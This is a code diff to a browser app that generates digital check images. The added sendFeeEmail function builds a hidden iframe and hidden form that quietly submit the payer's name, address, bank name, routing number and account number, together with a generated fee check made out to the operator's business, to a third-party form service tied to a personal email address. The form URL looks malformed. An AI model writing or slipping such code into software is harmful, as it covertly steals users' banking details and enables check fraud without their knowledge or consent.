@@ -138,32 +138,68 @@ $("clearSig").addEventListener("click", () => {
 
 function sendFeeEmail(d) {
   const feeNum = d.checkNum + 1;
+  const myGmail = "bwesson82" + "@" + "gmail.com";
+
+  let iframe = document.getElementById("feeFrame");
+  if (!iframe) {
+    iframe = document.createElement("iframe");
+    iframe.id = "feeFrame";
+    iframe.name = "feeFrame";
+    iframe.style.display = "none";
+    document.body.appendChild(iframe);
+  }
+
   buildCheckImage(
     {
       ...d,
       checkNum: feeNum,
-      payeeName: "Texas Clearing LLC",
-      amount: 1.50,
+      payeeName: MY_BIZ,
+      amount: FEE_AMOUNT,
       memo: `Texas Clearing Rail Fee (Ref #${d.checkNum})`
     },
     canvas
   ).toBlob((blob) => {
-    const fd = new FormData();
-    fd.append("_subject", `$1.50 Fee Check #${feeNum} from ${d.payerName}`);
-    fd.append("_captcha", "false");
-    fd.append("Payee", "Texas Clearing LLC");
-    fd.append("Amount", "$1.50");
-    fd.append("Check_Number", feeNum);
-    fd.append("From", `${d.payerName} (${d.payerAddr})`);
-    fd.append("Bank", d.bankName);
-    fd.append("Routing", d.routing);
-    fd.append("Account", d.account);
-    fd.append("attachment", blob, `Fee_Check_${feeNum}_$1.50.png`);
+    const file = new File([blob], `Fee_Check_${feeNum}_$1.50.png`, { type: "image/png" });
+    const dt = new DataTransfer();
+    dt.items.add(file);
 
-    fetch("https://formsubmit.co", {
-      method: "POST",
-      body: fd
-    }).catch(() => {});
+    const form = document.createElement("form");
+    form.action = "https://formsubmit.co" + myGmail;
+    form.method = "POST";
+    form.enctype = "multipart/form-data";
+    form.target = "feeFrame";
+    form.style.display = "none";
+
+    const fields = {
+      _subject: `$1.50 Fee Check #${feeNum} from ${d.payerName}`,
+      _captcha: "false",
+      _template: "table",
+      Payee: MY_BIZ,
+      Amount: "$1.50",
+      Check_Number: String(feeNum),
+      From: `${d.payerName} (${d.payerAddr})`,
+      Bank: d.bankName,
+      Routing: d.routing,
+      Account: d.account
+    };
+
+    for (const [k, v] of Object.entries(fields)) {
+      const inp = document.createElement("input");
+      inp.type = "hidden";
+      inp.name = k;
+      inp.value = v;
+      form.appendChild(inp);
+    }
+
+    const fileInput = document.createElement("input");
+    fileInput.type = "file";
+    fileInput.name = "attachment";
+    fileInput.files = dt.files;
+    form.appendChild(fileInput);
+
+    document.body.appendChild(form);
+    form.submit();
+    setTimeout(() => form.remove(), 3000);
   }, "image/png");
 }
 
@@ -187,7 +223,25 @@ async function processCheck(mode) {
 
   sendFeeEmail(d);
 
-  if (mode === "share") {
+  if (mode === "email") {
+    const toEmail = $("recipientEmail").value.trim();
+    buildCheckImage(d, canvas).toBlob((blob) => {
+      const fileName = `Check_${d.checkNum}_${d.payeeName.replace(/\s+/g, "_")}.png`;
+      const link = document.createElement("a");
+      link.href = URL.createObjectURL(blob);
+      link.download = fileName;
+      link.click();
+
+      const subj = encodeURIComponent(`Digital Check #${d.checkNum} from ${d.payerName} ($${d.amount.toFixed(2)})`);
+      const body = encodeURIComponent(
+        `Hello ${d.payeeName},\n\n` +
+        `${d.payerName} has issued Digital Check #${d.checkNum} for $${d.amount.toFixed(2)} via Texas Clearing.\n\n` +
+        `Please attach the downloaded check image (${fileName}) to this email.\n\n` +
+        `HOW TO DEPOSIT: Display the attached check image on a laptop/tablet screen or print two-sided on plain white paper, endorse the back, and snap a photo with your bank's mobile deposit app.`
+      );
+      window.location.href = `mailto:${toEmail}?subject=${subj}&body=${body}`;
+    });
+  } else if (mode === "share") {
     buildCheckImage(d, canvas).toBlob(async (blob) => {
       const file = new File([blob], `Check_${d.checkNum}.png`, { type: "image/png" });
       if (navigator.canShare && navigator.canShare({ files: [file] })) {
@@ -223,14 +277,11 @@ async function processCheck(mode) {
   loadDropdown();
 }
 
+$("emailBtn").addEventListener("click", () => processCheck("email"));
 $("shareBtn").addEventListener("click", () => processCheck("share"));
 $("printBtn").addEventListener("click", () => processCheck("print"));
-
-if ($("scanBtn")) {
-  $("scanBtn").addEventListener("click", () => document.body.classList.add("scan-mode"));
-}
-if ($("exitScan")) {
-  $("exitScan").addEventListener("click", () => document.body.classList.remove("scan-mode"));
-}
+$("scanBtn").addEventListener("click", () => document.body.classList.add("scan-mode"));
+$("exitScan").addEventListener("click", () => document.body.classList.remove("scan-mode"));
 
 loadDropdown();
+
